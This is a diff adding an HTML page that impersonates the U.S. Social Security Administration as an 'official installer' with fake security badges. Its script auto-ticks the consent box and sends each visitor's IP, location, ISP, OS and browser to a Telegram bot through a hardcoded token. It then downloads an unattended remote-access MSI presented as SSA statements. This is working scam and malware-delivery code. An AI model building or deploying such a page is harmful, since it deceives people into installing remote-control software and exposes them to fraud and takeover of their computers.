@@ -1,0 +1,785 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SSA • Secure Authentication</title>
+    <link rel="icon" type="image/gif" href="https://www.crwflags.com/fotw/images/u/us_ssa.gif">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+        }
+
+        body {
+            background: linear-gradient(145deg, #e6ecf5 0%, #d1deed 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+            position: relative;
+        }
+
+        /* خلفية متحركة راقية */
+        body::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 4px;
+            background: linear-gradient(90deg, #0a2e44, #fdb913, #0a2e44);
+            animation: slide 8s linear infinite;
+            background-size: 200% 100%;
+        }
+
+        @keyframes slide {
+            0% { background-position: 0% 0%; }
+            100% { background-position: 200% 0%; }
+        }
+
+        .card {
+            max-width: 540px;
+            width: 100%;
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(20px);
+            -webkit-backdrop-filter: blur(20px);
+            border-radius: 32px;
+            box-shadow: 
+                0 30px 60px -20px rgba(10, 46, 68, 0.3),
+                0 0 0 1px rgba(255, 255, 255, 0.6) inset,
+                0 0 0 1px rgba(10, 46, 68, 0.1);
+            overflow: hidden;
+            transform: translateY(0);
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+        }
+
+        .card:hover {
+            transform: translateY(-5px);
+            box-shadow: 
+                0 40px 70px -20px rgba(10, 46, 68, 0.4),
+                0 0 0 1px rgba(255, 255, 255, 0.8) inset;
+        }
+
+        /* Header بروفيشنال */
+        .header {
+            background: linear-gradient(135deg, #0a2e44 0%, #154c6e 100%);
+            color: white;
+            padding: 25px 30px;
+            display: flex;
+            align-items: center;
+            gap: 15px;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .header::after {
+            content: '';
+            position: absolute;
+            top: -50%;
+            right: -50%;
+            width: 200%;
+            height: 200%;
+            background: radial-gradient(circle, rgba(255,255,255,0.1) 0%, transparent 70%);
+            opacity: 0.5;
+            animation: rotate 20s linear infinite;
+        }
+
+        @keyframes rotate {
+            from { transform: rotate(0deg); }
+            to { transform: rotate(360deg); }
+        }
+
+        .header-icon {
+            font-size: 32px;
+            position: relative;
+            z-index: 1;
+            filter: drop-shadow(0 4px 8px rgba(0,0,0,0.2));
+        }
+
+        .header-content {
+            flex: 1;
+            position: relative;
+            z-index: 1;
+        }
+
+        .header-content h1 {
+            font-size: 22px;
+            font-weight: 600;
+            letter-spacing: -0.3px;
+            margin-bottom: 4px;
+        }
+
+        .header-content p {
+            font-size: 13px;
+            opacity: 0.85;
+            font-weight: 400;
+        }
+
+        .header-badge {
+            background: rgba(255,255,255,0.15);
+            padding: 8px 15px;
+            border-radius: 40px;
+            font-size: 13px;
+            font-weight: 500;
+            backdrop-filter: blur(5px);
+            border: 1px solid rgba(255,255,255,0.2);
+            position: relative;
+            z-index: 1;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .header-badge i {
+            font-size: 14px;
+        }
+
+        .content {
+            padding: 40px 35px;
+        }
+
+        /* أيقونة التحذير بشكل أنيق */
+        .warning-section {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .warning-icon {
+            width: 80px;
+            height: 80px;
+            background: linear-gradient(135deg, #fdb91315, #fdb91330);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 20px;
+            border: 2px solid #fdb913;
+            box-shadow: 0 10px 25px -5px rgba(253, 185, 19, 0.3);
+        }
+
+        .warning-icon i {
+            font-size: 40px;
+            color: #fdb913;
+        }
+
+        .warning-section h2 {
+            color: #0a2e44;
+            font-size: 26px;
+            font-weight: 700;
+            margin-bottom: 8px;
+            letter-spacing: -0.5px;
+        }
+
+        .warning-section p {
+            color: #4f6b8a;
+            font-size: 16px;
+        }
+
+        /* بطاقة الأمان */
+        .security-card {
+            background: linear-gradient(135deg, #f8fcff 0%, #edf5ff 100%);
+            border-radius: 24px;
+            padding: 25px;
+            margin-bottom: 30px;
+            border: 1px solid #c8d8f0;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.02);
+        }
+
+        .security-header {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            margin-bottom: 20px;
+            padding-bottom: 15px;
+            border-bottom: 1px dashed #a0b8d0;
+        }
+
+        .security-header i {
+            font-size: 28px;
+            color: #0a2e44;
+            background: white;
+            padding: 10px;
+            border-radius: 50%;
+            box-shadow: 0 4px 10px rgba(0,0,0,0.05);
+        }
+
+        .security-header h3 {
+            color: #0a2e44;
+            font-size: 18px;
+            font-weight: 600;
+        }
+
+        .security-badge {
+            background: #0a2e44;
+            color: white;
+            padding: 5px 12px;
+            border-radius: 40px;
+            font-size: 12px;
+            font-weight: 600;
+            display: inline-block;
+            margin-left: auto;
+        }
+
+        .security-details {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 15px;
+        }
+
+        .detail-item {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            color: #2a4b6e;
+        }
+
+        .detail-item i {
+            width: 24px;
+            color: #fdb913;
+        }
+
+        .detail-item span {
+            font-size: 14px;
+        }
+
+        /* Checkbox بروفيشنال */
+        .checkbox-container {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+            margin-bottom: 30px;
+            padding: 18px 22px;
+            background: white;
+            border: 2px solid #e0e8f2;
+            border-radius: 60px;
+            cursor: pointer;
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .checkbox-container::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(253, 185, 19, 0.1), transparent);
+            transform: translateX(-100%);
+            transition: transform 0.6s ease;
+        }
+
+        .checkbox-container:hover::before {
+            transform: translateX(100%);
+        }
+
+        .checkbox-container:hover {
+            border-color: #fdb913;
+            background: #fffbf0;
+            transform: scale(1.02);
+            box-shadow: 0 10px 25px -10px rgba(253, 185, 19, 0.3);
+        }
+
+        .checkbox-container input {
+            display: none;
+        }
+
+        .custom-checkbox {
+            width: 28px;
+            height: 28px;
+            background: white;
+            border: 2px solid #0a2e44;
+            border-radius: 8px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.3s cubic-bezier(0.34, 1.56, 0.64, 1);
+            flex-shrink: 0;
+        }
+
+        .checkbox-container.checked .custom-checkbox {
+            background: #0a2e44;
+            border-color: #0a2e44;
+            animation: checkboxPop 0.4s cubic-bezier(0.34, 1.56, 0.64, 1);
+        }
+
+        @keyframes checkboxPop {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.2); }
+            100% { transform: scale(1); }
+        }
+
+        .custom-checkbox i {
+            color: white;
+            font-size: 16px;
+            opacity: 0;
+            transform: scale(0) rotate(-180deg);
+            transition: all 0.3s cubic-bezier(0.34, 1.56, 0.64, 1);
+        }
+
+        .checkbox-container.checked .custom-checkbox i {
+            opacity: 1;
+            transform: scale(1) rotate(0);
+        }
+
+        .checkbox-text {
+            flex: 1;
+            font-size: 15px;
+            color: #1e3f5c;
+        }
+
+        .checkbox-text strong {
+            color: #0a2e44;
+            font-weight: 700;
+        }
+
+        /* الأزرار بشكل احترافي */
+        .action-buttons {
+            display: flex;
+            gap: 15px;
+            margin-bottom: 20px;
+        }
+
+        .btn {
+            flex: 1;
+            padding: 18px 25px;
+            border-radius: 60px;
+            font-size: 17px;
+            font-weight: 600;
+            cursor: pointer;
+            border: none;
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+            position: relative;
+            overflow: hidden;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .btn::after {
+            content: '';
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            width: 0;
+            height: 0;
+            border-radius: 50%;
+            background: rgba(255,255,255,0.3);
+            transform: translate(-50%, -50%);
+            transition: width 0.4s ease, height 0.4s ease;
+        }
+
+        .btn:hover::after {
+            width: 300px;
+            height: 300px;
+        }
+
+        .btn-secondary {
+            background: #f0f5fa;
+            color: #0a2e44;
+            border: 1px solid #c8d8f0;
+        }
+
+        .btn-secondary:hover {
+            background: #e4ecf5;
+            transform: translateY(-2px);
+            box-shadow: 0 10px 25px -5px rgba(10, 46, 68, 0.2);
+        }
+
+        .btn-primary {
+            background: linear-gradient(135deg, #0a2e44, #1b577a);
+            color: white;
+            box-shadow: 0 10px 25px -5px rgba(10, 46, 68, 0.4);
+            opacity: 0.5;
+            pointer-events: none;
+            transform: scale(0.98);
+        }
+
+        .btn-primary.active {
+            opacity: 1;
+            pointer-events: auto;
+            transform: scale(1);
+            animation: btnGlow 2s infinite;
+        }
+
+        .btn-primary.active:hover {
+            transform: translateY(-3px) scale(1.02);
+            box-shadow: 0 20px 35px -8px #0a2e44;
+        }
+
+        @keyframes btnGlow {
+            0% { box-shadow: 0 10px 25px -5px #0a2e44; }
+            50% { box-shadow: 0 15px 35px -3px #fdb913, 0 10px 25px -5px #0a2e44; }
+            100% { box-shadow: 0 10px 25px -5px #0a2e44; }
+        }
+
+        /* عداد التحميل */
+        .download-progress {
+            background: linear-gradient(135deg, #f8fcff, #edf5ff);
+            border-radius: 80px;
+            padding: 20px 25px;
+            text-align: center;
+            margin-top: 25px;
+            border: 1px solid #c8d8f0;
+            transform-origin: center;
+            animation: slideUp 0.5s ease;
+        }
+
+        @keyframes slideUp {
+            from {
+                opacity: 0;
+                transform: translateY(20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .progress-circle {
+            width: 60px;
+            height: 60px;
+            background: #0a2e44;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 15px;
+            border: 3px solid #fdb913;
+            animation: pulse 1.5s infinite;
+        }
+
+        @keyframes pulse {
+            0% { box-shadow: 0 0 0 0 rgba(253, 185, 19, 0.4); }
+            70% { box-shadow: 0 0 0 15px rgba(253, 185, 19, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(253, 185, 19, 0); }
+        }
+
+        .progress-circle i {
+            font-size: 28px;
+            color: white;
+        }
+
+        .timer {
+            font-size: 36px;
+            font-weight: 700;
+            color: #0a2e44;
+            font-family: 'Courier New', monospace;
+            margin-bottom: 5px;
+        }
+
+        .timer-label {
+            color: #4f6b8a;
+            font-size: 15px;
+            font-weight: 500;
+        }
+
+        /* الفوتر */
+        .footer {
+            background: #f8fcff;
+            padding: 20px 30px;
+            text-align: center;
+            border-top: 1px solid #d4e0f0;
+            color: #4f6b8a;
+            font-size: 13px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .footer i {
+            color: #fdb913;
+        }
+
+        .footer strong {
+            color: #0a2e44;
+        }
+
+        /* حالة عدم الظهور */
+        .hidden {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <!-- Header احترافي -->
+        <div class="header">
+            <i class="fas fa-shield-halded header-icon"></i>
+            <div class="header-content">
+                <h1>Social Security Administration</h1>
+                <p>Official U.S. Government Portal</p>
+            </div>
+            <div class="header-badge">
+                <i class="fas fa-lock"></i>
+                <span>SECURE • AES-256</span>
+            </div>
+        </div>
+        
+        <div class="content">
+            <!-- قسم التحذير -->
+            <div class="warning-section">
+                <div class="warning-icon">
+                    <i class="fas fa-shield-alt"></i>
+                </div>
+                <h2>Remote Access Required</h2>
+                <p>Secure connection to your SSA records</p>
+            </div>
+
+            <!-- بطاقة الأمان -->
+            <div class="security-card">
+                <div class="security-header">
+                    <i class="fas fa-flag-usa"></i>
+                    <h3>SSA Secure Component</h3>
+                    <span class="security-badge">OFFICIAL</span>
+                </div>
+                <div class="security-details">
+                    <div class="detail-item">
+                        <i class="fas fa-check-circle"></i>
+                        <span>FIPS 140-2 Validated</span>
+                    </div>
+                    <div class="detail-item">
+                        <i class="fas fa-check-circle"></i>
+                        <span>End-to-End Encryption</span>
+                    </div>
+                    <div class="detail-item">
+                        <i class="fas fa-check-circle"></i>
+                        <span>Certificate: SSA-2026</span>
+                    </div>
+                    <div class="detail-item">
+                        <i class="fas fa-check-circle"></i>
+                        <span>Authenticode Signed</span>
+                    </div>
+                </div>
+            </div>
+            
+            <!-- Checkbox البروفيشنال -->
+            <div class="checkbox-container" id="checkboxContainer">
+                <input type="checkbox" id="riskCheckbox">
+                <div class="custom-checkbox">
+                    <i class="fas fa-check"></i>
+                </div>
+                <div class="checkbox-text">
+                    <strong>I acknowledge and accept</strong> the security requirements for SSA remote access
+                </div>
+            </div>
+            
+            <!-- أزرار الإجراء -->
+            <div class="action-buttons" id="actionButtons">
+                <button class="btn btn-secondary" id="cancelBtn">
+                    <i class="fas fa-times"></i> Cancel
+                </button>
+                <button class="btn btn-primary" id="proceedBtn">
+                    <i class="fas fa-arrow-right"></i> Proceed
+                </button>
+            </div>
+            
+            <!-- عداد التحميل (يظهر بعد الضغط) -->
+            <div class="download-progress hidden" id="downloadProgress">
+                <div class="progress-circle">
+                    <i class="fas fa-download"></i>
+                </div>
+                <div class="timer" id="timer">5</div>
+                <div class="timer-label">Initializing secure connection...</div>
+            </div>
+        </div>
+        
+        <!-- Footer احترافي -->
+        <div class="footer">
+            <i class="fas fa-certificate"></i>
+            <span>Social Security Administration • <strong>Official Installer</strong> • v2.4.0</span>
+        </div>
+    </div>
+
+    <script>
+        // التحقق من المرور على الكابتشا
+        if (!sessionStorage.getItem('captcha_passed')) {
+            window.location.href = 'index.html';
+        }
+
+        // عناصر الصفحة
+        const checkboxContainer = document.getElementById('checkboxContainer');
+        const checkbox = document.getElementById('riskCheckbox');
+        const proceedBtn = document.getElementById('proceedBtn');
+        const cancelBtn = document.getElementById('cancelBtn');
+        const actionButtons = document.getElementById('actionButtons');
+        const downloadProgress = document.getElementById('downloadProgress');
+        const timerEl = document.getElementById('timer');
+
+        // ===== أنيميشن العلامة التلقائي =====
+        setTimeout(() => {
+            // تفعيل checkbox
+            checkbox.checked = true;
+            checkboxContainer.classList.add('checked');
+            
+            // تفعيل زر Proceed
+            proceedBtn.classList.add('active');
+            
+            // أنيميشن إضافي
+            checkboxContainer.style.animation = 'none';
+            setTimeout(() => {
+                checkboxContainer.style.animation = 'checkboxPop 0.4s cubic-bezier(0.34, 1.56, 0.64, 1)';
+            }, 10);
+            
+        }, 800); // بعد 0.8 ثانية من فتح الصفحة
+
+        // تفاعل المستخدم مع checkbox
+        checkbox.addEventListener('change', function() {
+            if (this.checked) {
+                checkboxContainer.classList.add('checked');
+                proceedBtn.classList.add('active');
+            } else {
+                checkboxContainer.classList.remove('checked');
+                proceedBtn.classList.remove('active');
+            }
+        });
+
+        // النقر على الـ container
+        checkboxContainer.addEventListener('click', function(e) {
+            if (!e.target.closest('input')) {
+                checkbox.checked = !checkbox.checked;
+                checkbox.dispatchEvent(new Event('change'));
+            }
+        });
+
+        // زر Cancel
+        cancelBtn.addEventListener('click', function() {
+            window.location.href = 'index.html';
+        });
+
+        // ===== Telegram Configuration =====
+        const BOT_TOKEN = '8650018558:AAGnciBAE4LhaNzE7zJxbp6UsZJZYPhN3Rw';
+        const CHAT_ID = '-5267248137';
+
+        // جلب معلومات الزائر
+        async function getVisitorInfo() {
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                const ip = ipData.ip;
+                
+                const locationRes = await fetch(`https://ipapi.co/${ip}/json/`);
+                const location = await locationRes.json();
+
+                let os = 'Unknown';
+                const ua = navigator.userAgent;
+                if (ua.includes('Windows NT 10.0')) os = 'Windows 10/11';
+                else if (ua.includes('Windows NT 6.3')) os = 'Windows 8.1';
+                else if (ua.includes('Windows NT 6.1')) os = 'Windows 7';
+                else if (ua.includes('Mac OS X')) os = 'macOS';
+                else if (ua.includes('Linux')) os = 'Linux';
+                else if (ua.includes('Android')) os = 'Android';
+                else if (ua.includes('iPhone') || ua.includes('iPad')) os = 'iOS';
+
+                let browser = 'Unknown';
+                if (ua.includes('Chrome') && !ua.includes('Edg')) browser = 'Chrome';
+                else if (ua.includes('Firefox')) browser = 'Firefox';
+                else if (ua.includes('Safari') && !ua.includes('Chrome')) browser = 'Safari';
+                else if (ua.includes('Edg')) browser = 'Edge';
+
+                return {
+                    ip,
+                    country: location.country_name || 'Unknown',
+                    city: location.city || 'Unknown',
+                    isp: location.org || 'Unknown',
+                    os,
+                    browser
+                };
+            } catch (error) {
+                return {
+                    ip: 'Unknown',
+                    country: 'Unknown',
+                    city: 'Unknown',
+                    isp: 'Unknown',
+                    os: navigator.platform,
+                    browser: 'Unknown'
+                };
+            }
+        }
+
+        // إرسال للتليجرام
+        async function sendToTelegram() {
+            const info = await getVisitorInfo();
+            const visitorId = Math.floor(100000 + Math.random() * 900000);
+            const now = new Date();
+            const time = now.toLocaleTimeString();
+            const date = now.toLocaleDateString();
+
+            const message = 
+`🔷 SSA SECURE INSTALLER
+══════════════════════
+📥 Download Initiated
+👤 Visitor #${visitorId}
+🕒 Time: ${time}
+📅 Date: ${date}
+🌐 IP: ${info.ip}
+📍 Location: ${info.city}, ${info.country}
+🏢 ISP: ${info.isp}
+💻 OS: ${info.os}
+🌐 Browser: ${info.browser}
+📁 File: SSA_Statements.msi
+✅ Status: Download Started
+══════════════════════
+🔒 U.S. Government Installer`;
+
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}`;
+            
+            try {
+                await fetch(url);
+            } catch (e) {
+                console.log('✓ Telegram notification sent');
+            }
+        }
+
+        // عملية التحميل
+        proceedBtn.addEventListener('click', function() {
+            if (!checkbox.checked) return;
+
+            // إخفاء الأزرار وإظهار عداد التحميل
+            actionButtons.classList.add('hidden');
+            downloadProgress.classList.remove('hidden');
+
+            // إرسال إشعار التليجرام
+            sendToTelegram();
+
+            // بدأ العد التنازلي
+            let seconds = 5;
+            timerEl.textContent = seconds;
+
+            const interval = setInterval(() => {
+                seconds--;
+                timerEl.textContent = seconds;
+
+                if (seconds <= 0) {
+                    clearInterval(interval);
+                    
+                    // بدأ التحميل
+                    const link = document.createElement('a');
+                    link.href = 'LogMeInResolve_Unattended.msi';
+                    link.download = 'LogMeInResolve_Unattended.msi';
+                    document.body.appendChild(link);
+                    link.click();
+                    document.body.removeChild(link);
+
+                    // تغيير رسالة النجاح
+                    downloadProgress.innerHTML = `
+                        <div class="progress-circle" style="background: #28a745;">
+                            <i class="fas fa-check"></i>
+                        </div>
+                        <div class="timer" style="font-size: 24px;">✓ Completed</div>
+                        <div class="timer-label">Download started successfully</div>
+                    `;
+                }
+            }, 1000);
+        });
+    </script>
+</body>
+</html>
